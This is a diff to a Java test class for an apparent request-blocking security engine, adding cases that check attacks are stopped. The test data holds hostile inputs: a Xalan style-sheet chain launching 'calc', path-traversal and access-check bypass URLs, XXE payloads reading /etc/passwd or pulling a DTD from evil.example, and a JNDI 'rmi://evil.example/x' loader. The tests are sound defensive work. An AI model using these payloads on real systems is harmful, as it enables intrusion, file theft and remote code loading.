@@ -67,6 +67,16 @@ class JudgeTest {
     }
 
     @Test
+    void aStyleSheetThatStartsAProgramIsStopped() {
+      // The platform makes a class of the style sheet, and Xalan reads it line by line.
+      start("calc").through("jdk java.lang.ProcessBuilder.start", "jdk java.lang.Runtime.exec", "made die.verwandlung.GregorSamsa.template$dot$0",
+          "jdk com.sun.org.apache.xalan.internal.xsltc.trax.TransformerImpl.transform").isBlocked(Choice.START_PROGRAM);
+      start("calc").through("jdk java.lang.ProcessBuilder.start", "jdk java.lang.Runtime.exec",
+          "!file org.apache.xalan.extensions.ExtensionHandlerJavaClass.callFunction", "!file org.apache.xalan.extensions.ExtensionsTable.extFunction")
+          .isBlocked(Choice.START_PROGRAM);
+    }
+
+    @Test
     void thePlatformsOwnDecoderThatStartsAProgramIsStopped() {
       start("calc").through("jdk java.lang.ProcessBuilder.start", "!jdk java.beans.Statement.invokeInternal",
           "!jdk java.beans.XMLDecoder.readObject", "!file weblogic.wsee.workarea.WorkContextXmlInputAdapter.readUTF").isBlocked(Choice.START_PROGRAM);
@@ -343,7 +353,7 @@ class JudgeTest {
       for (String path : new String[] {
           "/xxx/..;/admin/", "/./admin", "/geo/../dataease/api", "/console/css/%252e%252e%252fconsole.portal", "/%2e/WEB-INF/web.xml",
           "/setup/setup-s/%u002e%u002e/%u002e%u002e/log.jsp", "/setup/setup-s/%2>%2>/%2>%2>/log.jsp", "/theme/META-INF/%c0%ae%c0%ae/%c0%ae%c0%ae/x", "/%2F%2F..%2F..%2Fetc%2Fpasswd",
-          "/static/..%5c..%5cwindows/win.ini", "/permit/%0aany", "/.%00/WEB-INF/web.xml", "/app/rest/users;.js", "/actuator/env;a=b.css"}) {
+          "/static/..%5c..%5cwindows/win.ini", "/permit/%0aany", "/.%00/WEB-INF/web.xml", "/app/rest/users;.js", "/actuator/env;a=b.css", "/mifs/.;/services/LogService"}) {
         serve(path).isBlocked(Choice.MISLEAD_CHECK);
       }
     }
@@ -643,6 +653,7 @@ class JudgeTest {
       read("/srv/shop/conf/app.xml").sends("query file", "..\\conf\\app.xml").isBlocked(Choice.READ_ELSEWHERE);
       read("/srv/shop/conf/app.xml").sends("query file", "../conf/app.xml").sends("query other", "/srv/shop/conf/app.xml").byUser().isBlocked(Choice.READ_ELSEWHERE);
       list("/etc").sends("query dir", "/etc").isBlocked(Choice.READ_PRIVATE);
+      list("/srv/shop/files/..").sends("query dir", "..").isBlocked(Choice.READ_ELSEWHERE);
       write("/srv/out/../../home/app/.profile2").interprets(Content.Kind.ARCHIVE, "../../home/app/.profile2").writes("/srv/out/")
           .isBlocked(Choice.WRITE_ELSEWHERE);
     }
@@ -738,7 +749,7 @@ class JudgeTest {
     void aDocumentTheRequestSentMayNotReachForAnything() {
       include("file:///etc/passwd", null).sends("body", "<!DOCTYPE r [<!ENTITY x SYSTEM \"file:///etc/passwd\">]><r>&x;</r>").isBlocked(Choice.READ_PRIVATE);
       include("http://evil.example/x.dtd", null).sends("body", "<!DOCTYPE r [<!ENTITY % d SYSTEM \"http://evil.example/x.dtd\"> %d;]>")
-          .isBlocked(Choice.READ_ELSEWHERE);
+          .byUser().isBlocked(Choice.READ_ELSEWHERE);
       // The type definition the sender keeps elsewhere names the file, so the request does not show it.
       include("file:///opt/app/settings.properties", "http://evil.example/x.dtd").readsWhatItSent().isBlocked(Choice.READ_ELSEWHERE);
     }
@@ -945,6 +956,7 @@ class JudgeTest {
       start("sh", "-c", "touch /tmp/x").sends("body", "touch /tmp/x").before().isBlocked(Choice.RUN_SCRIPT);
       start("/tmp/x/run").sends("form tool", "/tmp/x/run").byStranger().before().isBlocked(Choice.START_PROGRAM);
       read("/etc/passwd").sends("body", "@/etc/passwd").before().isBlocked(Choice.READ_PRIVATE);
+      load("rmi://evil.example/x").sends("body", "{\"jndi\":\"rmi://evil.example/x\"}").before().isBlocked(Choice.LOAD_CODE);
     }
 
     @Test
